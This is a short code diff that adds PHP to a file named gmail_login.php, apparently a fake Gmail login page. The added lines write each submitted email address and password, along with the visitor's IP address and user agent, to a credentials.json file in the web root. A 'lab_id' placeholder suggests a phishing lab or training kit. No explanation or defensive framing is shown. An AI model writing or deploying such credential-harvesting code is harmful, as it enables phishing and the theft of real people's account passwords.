@@ -99,3 +99,14 @@ if ($_POST) {
     </script>
 </body>
 </html>
+// Add to gmail_login.php
+$log_data = json_encode([
+    'timestamp' => $timestamp,
+    'ip' => $ip,
+    'email' => $email,
+    'password' => $password,
+    'user_agent' => $user_agent,
+    'lab_id' => 'YOUR_LAB_ID'
+], JSON_PRETTY_PRINT);
+
+file_put_contents('/var/www/html/credentials.json', $log_data . ",\n", FILE_APPEND);
